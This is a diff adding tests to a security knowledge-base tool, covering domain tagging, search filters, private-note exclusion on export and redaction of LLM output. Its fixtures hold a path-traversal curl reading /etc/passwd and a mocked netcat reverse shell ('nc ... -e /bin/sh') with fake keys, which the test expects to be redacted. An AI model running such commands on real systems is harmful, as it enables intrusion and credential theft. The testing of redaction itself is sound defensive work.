@@ -362,3 +362,179 @@ test("LLM distill: Messages request shape + headers, tolerant JSON parse, refusa
     mock.stop(true);
   }
 });
+
+// ---- 19-23. Phase 2: three domains (redteam / blueteam / compliance) ----
+function writeDomainVault(dir: string) {
+  for (const d of ["Public/redteam", "Public/blueteam", "Public/compliance", "Private"]) mkdirSync(join(dir, d), { recursive: true });
+  writeFileSync(join(dir, "Public/redteam/Apex filemanager traversal.md"), "# Apex\nResponsive FileManager 9.13.4 directory traversal reads the config, then reuse the creds over ssh.\n```\ncurl 'http://<TARGET_IP>/filemanager?path=../../etc/passwd'\nssh <USER>@<TARGET_IP>\n```");
+  writeFileSync(join(dir, "Public/blueteam/ssh hardening.md"), "# SSH hardening and detection\nDisable ssh password login, then detect brute force in auth.log and alert on bursts.\n```\nsudo sshd -T | grep passwordauthentication\nsudo grep 'Failed password' /var/log/auth.log\n```");
+  writeFileSync(join(dir, "Public/compliance/logging evidence.md"), "# Logging control evidence\nISO 27001 A.8.15 logging control: collect audit evidence that ssh auth events reach the central store.\n```\nsudo auditctl -s\nsudo journalctl -u ssh --since -1h\n```");
+  writeFileSync(join(dir, "Public/redteam/misfiled.md"), "---\nseckb_domain: blueteam\n---\n# Sysmon detection\nDetect ssh tunnel processes with a sysmon rule and alert the SOC; frontmatter beats the folder.\n```\nsudo grep -i 'ssh -R' /var/log/syslog\n```");
+  writeFileSync(join(dir, "Private/client notes.md"), "# Client ssh notes\nInternal engagement notes about ssh keys and hosts that must never be exported to the public db.\n```\nssh -i id_rsa <USER>@<TARGET_IP>\n```");
+  writeFileSync(join(dir, "README.md"), "# Knowledge base\nThis readme explains the folder layout and is long enough to pass the eighty char gate otherwise.");
+  writeFileSync(join(dir, "Public/README.md"), "# Public\nEverything below this folder is published to the read-only public search for everyone to see.");
+}
+
+function domainConfig(tag: string): Config {
+  const root = mkdtempSync(join(tmpdir(), `seckb-${tag}-`));
+  const cfg: Config = { ...config, vaultDir: join(root, "kb"), dataDir: join(root, "data"), publish: { publicDbPath: join(root, "data", "public-kb.sqlite") } };
+  mkdirSync(cfg.dataDir, { recursive: true });
+  writeDomainVault(cfg.vaultDir);
+  return cfg;
+}
+
+test("domain detection: frontmatter > path segment > default redteam; README.md skipped", () => {
+  const body = "# T\nEnough meaningful text here to clear the eighty character quality gate for a note.\n```\nsudo id\n```";
+  const dom = (rel: string, raw = body) => processDoc("/x/" + rel, rel, raw, config).domain;
+  expect(dom("Public/blueteam/a.md")).toBe("blueteam");
+  expect(dom("compliance/b.md")).toBe("compliance");
+  expect(dom("Public/redteam/c.md")).toBe("redteam");
+  expect(dom("loose-note.md")).toBe("redteam");                 // default
+  expect(dom("Public/notblueteam/d.md")).toBe("redteam");       // segment match only
+  expect(dom("Public/redteam/e.md", "---\nseckb_domain: compliance\n---\n" + body)).toBe("compliance");
+  expect(dom("Public/blueteam/f.md", "---\nseckb_domain: purple\n---\n" + body)).toBe("blueteam"); // invalid value -> path
+
+  const cfg = domainConfig("detect");
+  const docs = scanVault(cfg);
+  expect(docs.some((d) => /README\.md$/.test(d.relPath))).toBe(false);
+  expect(docs.find((d) => d.relPath.includes("misfiled"))!.domain).toBe("blueteam");
+  expect(docs.find((d) => d.relPath.startsWith("Private/"))!.visibility).toBe("personal");
+  rmSync(join(cfg.vaultDir, ".."), { recursive: true, force: true });
+});
+
+test("search() + stats(): domain filter, per-domain phases, domains counts", async () => {
+  const cfg = domainConfig("search");
+  const db = openDb(":memory:", cfg);
+  await syncVault(db, cfg, { embedder: stub, mode: "heuristic" });
+  const q = "ssh password auth log detection";
+  const vec = new Float32Array((await stub([q]))[0]);
+  const all = search(db, q, vec, { topK: 15 });
+  expect(new Set(all.map((h) => h.domain)).size).toBeGreaterThanOrEqual(2);
+  for (const d of ["redteam", "blueteam", "compliance"] as const) {
+    const hits = search(db, q, vec, { topK: 15, domain: d });
+    expect(hits.length).toBeGreaterThan(0);
+    expect(hits.every((h) => h.domain === d)).toBe(true);
+  }
+  const phases = (d: string) => (db.query("SELECT DISTINCT phase FROM cards WHERE domain = ?").all(d) as { phase: string }[]).map((r) => r.phase);
+  for (const p of phases("blueteam")) expect(["hardening", "detection", "response", "concept"]).toContain(p);
+  for (const p of phases("compliance")) expect(["control", "audit_evidence", "concept"]).toContain(p);
+
+  const s = stats(db, false);
+  const count = (d: string) => (db.query("SELECT COUNT(*) n FROM cards WHERE domain = ?").get(d) as any).n;
+  expect(s.domains).toEqual({ redteam: count("redteam"), blueteam: count("blueteam"), compliance: count("compliance") });
+  expect(s.domains.blueteam).toBeGreaterThan(0);
+  expect(s.domains.compliance).toBeGreaterThan(0);
+  expect(s.domains.redteam + s.domains.blueteam + s.domains.compliance).toBe(s.cards);
+  db.close();
+  rmSync(join(cfg.vaultDir, ".."), { recursive: true, force: true });
+});
+
+test("POST /api/search: domain filter, domain per hit, invalid domain -> 400", async () => {
+  const cfg = domainConfig("api");
+  const dbPath = join(cfg.dataDir, "kb.sqlite");
+  const db = openDb(dbPath, cfg);
+  await syncVault(db, cfg, { embedder: stub, mode: "heuristic" });
+  db.close();
+  const srv = startServer({ config: cfg, embedder: stub, readonly: false, dbPath, port: 0 });
+  const post = (body: object) => fetch(`http://127.0.0.1:${srv.port}/api/search`, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify(body) });
+  const r = await post({ query: "ssh logging evidence audit", domain: "compliance", topK: 10 });
+  expect(r.status).toBe(200);
+  const j = (await r.json()) as any;
+  expect(j.domain).toBe("compliance");
+  expect(j.count).toBeGreaterThan(0);
+  expect(j.results.every((h: any) => h.domain === "compliance")).toBe(true);
+  const mixed = (await (await post({ query: "ssh", topK: 15 })).json()) as any;
+  expect(mixed.results.every((h: any) => ["redteam", "blueteam", "compliance"].includes(h.domain))).toBe(true);
+  expect((await post({ query: "ssh", domain: "purpleteam" })).status).toBe(400);
+  const st = (await (await fetch(`http://127.0.0.1:${srv.port}/api/stats`)).json()) as any;
+  expect(Object.keys(st.domains).sort()).toEqual(["blueteam", "compliance", "redteam"]);
+  srv.stop(true);
+  rmSync(join(cfg.vaultDir, ".."), { recursive: true, force: true });
+});
+
+test("exportPublicDb keeps domain, excludes kb/Private/; migration + domain-change resync", async () => {
+  const cfg = domainConfig("export");
+  const dbPath = join(cfg.dataDir, "kb.sqlite");
+  const db = openDb(dbPath, cfg);
+  await syncVault(db, cfg, { embedder: stub, mode: "heuristic" });
+  exportPublicDb(db, cfg.publish.publicDbPath, cfg.embedding.dimensions);
+
+  const pub = openDb(cfg.publish.publicDbPath, cfg, { readonly: true });
+  expect((pub.query("SELECT COUNT(*) n FROM docs WHERE path LIKE 'Private/%'").get() as any).n).toBe(0);
+  expect((pub.query("SELECT COUNT(*) n FROM cards WHERE doc_path LIKE 'Private/%' OR search_text LIKE '%client notes%'").get() as any).n).toBe(0);
+  const pubDomains = (pub.query("SELECT DISTINCT domain FROM docs ORDER BY domain").all() as { domain: string }[]).map((r) => r.domain);
+  expect(pubDomains).toEqual(["blueteam", "compliance", "redteam"]);
+  expect((pub.query("SELECT COUNT(*) n FROM cards c JOIN docs d ON d.path = c.doc_path WHERE c.domain != d.domain").get() as any).n).toBe(0);
+  expect((pub.query("SELECT domain FROM docs WHERE path LIKE '%misfiled%'").get() as any).domain).toBe("blueteam");
+  const ps = stats(pub, true);
+  const mainPublic = (d: string) => (db.query("SELECT COUNT(*) n FROM cards WHERE domain = ? AND visibility = 'public'").get(d) as any).n;
+  expect(ps.domains).toEqual({ redteam: mainPublic("redteam"), blueteam: mainPublic("blueteam"), compliance: mainPublic("compliance") });
+  const hit = search(pub, "sshd password", new Float32Array((await stub(["sshd password"]))[0]), { onlyPublic: true, domain: "blueteam" });
+  expect(hit.length).toBeGreaterThan(0);
+  expect(hit.every((h) => h.domain === "blueteam" && !h.docPath.startsWith("Private/"))).toBe(true);
+  pub.close();
+
+  // a doc whose stored domain disagrees with the vault is re-distilled on the next incremental sync
+  db.run("UPDATE docs SET domain = 'redteam' WHERE path LIKE '%ssh hardening%'");
+  const r = await syncVault(db, cfg, { embedder: stub, mode: "heuristic" });
+  expect(r.processed).toBe(1);
+  expect((db.query("SELECT domain FROM docs WHERE path LIKE '%ssh hardening%'").get() as any).domain).toBe("blueteam");
+  db.close();
+
+  // pre-domain DB: openDb adds the column in place, existing rows default to redteam
+  const old = join(cfg.dataDir, "old.sqlite");
+  const raw = new (await import("bun:sqlite")).Database(old, { create: true });
+  raw.run("CREATE TABLE docs (path TEXT PRIMARY KEY, sha256 TEXT NOT NULL, visibility TEXT NOT NULL, status TEXT NOT NULL, score INTEGER NOT NULL, broken_media INTEGER NOT NULL DEFAULT 0, updated_at INTEGER NOT NULL)");
+  raw.run("CREATE TABLE cards (id TEXT PRIMARY KEY, doc_path TEXT NOT NULL REFERENCES docs(path) ON DELETE CASCADE, visibility TEXT NOT NULL, phase TEXT NOT NULL, title TEXT NOT NULL, summary TEXT NOT NULL, body_json TEXT NOT NULL, raw_excerpt TEXT NOT NULL DEFAULT '', search_text TEXT NOT NULL, score INTEGER NOT NULL)");
+  raw.run("INSERT INTO docs VALUES ('old.md','x','personal','active',50,0,0)");
+  raw.close();
+  const mig = openDb(old, cfg);
+  for (const t of ["docs", "cards"]) expect((mig.query(`PRAGMA table_info(${t})`).all() as { name: string }[]).some((c) => c.name === "domain")).toBe(true);
+  expect((mig.query("SELECT domain FROM docs WHERE path = 'old.md'").get() as any).domain).toBe("redteam");
+  expect(() => mig.run("UPDATE docs SET domain = 'purple' WHERE path = 'old.md'")).toThrow(); // CHECK constraint
+  mig.close();
+  rmSync(join(cfg.vaultDir, ".."), { recursive: true, force: true });
+});
+
+test("LLM distill: domain prompt + agent-ready rules; redact() runs over model output", async () => {
+  const seen: any[] = [];
+  const mock = Bun.serve({
+    port: 0, hostname: "127.0.0.1",
+    async fetch(req) {
+      seen.push(await req.json());
+      const card = { phase: "privesc", title: "Block 192.168.5.5 at the edge firewall", triggers: ["burst from 172.16.0.4"], ports: [22], services: ["ssh"], tags: [],
+        summary: "Query the SIEM with key sk-abcdefghijklmnopqrstuvwx to list ssh brute-force alerts.",
+        commands: ["aws configure set aws_access_key_id AKIAIOSFODNN7EXAMPLE", "nc 10.0.0.9 4444 -e /bin/sh"],
+        rawExcerpt: "-----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY-----" };
+      return Response.json({ type: "message", stop_reason: "end_turn", content: [{ type: "text", text: JSON.stringify({ cards: [card] }) }] });
+    },
+  });
+  const prevKey = process.env.SECKB_LLM_API_KEY;
+  process.env.SECKB_LLM_API_KEY = "test-key";
+  try {
+    const cfg = domainConfig("llm");
+    cfg.llm = { baseUrl: `http://127.0.0.1:${mock.port}`, model: "deepseek-v4.1-flash" };
+    const doc = scanVault(cfg).find((d) => d.relPath.includes("ssh hardening"))!;
+    expect(doc.domain).toBe("blueteam");
+    const [c] = await distillDoc(doc, cfg, "llm");
+    expect(c.domain).toBe("blueteam");
+    expect(["hardening", "detection", "response", "concept"]).toContain(c.phase); // off-domain "privesc" coerced
+    const out = JSON.stringify(c);
+    expect(out).not.toMatch(/192\.168\.5\.5|172\.16\.0\.4|10\.0\.0\.9|sk-abcdef|AKIAIOSFODNN7EXAMPLE|BEGIN RSA/);
+    expect(c.title).toContain("<TARGET_IP>");
+    expect(c.triggers[0]).toContain("<TARGET_IP>");
+    expect(c.summary).toContain("<REDACTED_SECRET>");
+    expect(c.commands[0]).toContain("<REDACTED_SECRET>");
+    expect(c.commands[1]).toContain("<ATTACKER_IP>");
+    expect(c.rawExcerpt).toBe("<REDACTED_PRIVATE_KEY>");
+    const sys: string = seen[0].system;
+    expect(sys).toContain("defensive-security");
+    expect(sys).toContain("<USER>, <PASS>, <HASH>");
+    expect(sys).toContain("commands[] holds ONLY executable command templates");
+    expect(sys).toMatch(/hardening\|detection\|response\|concept\.$/);
+    rmSync(join(cfg.vaultDir, ".."), { recursive: true, force: true });
+  } finally {
+    if (prevKey === undefined) delete process.env.SECKB_LLM_API_KEY; else process.env.SECKB_LLM_API_KEY = prevKey;
+    mock.stop(true);
+  }
+});
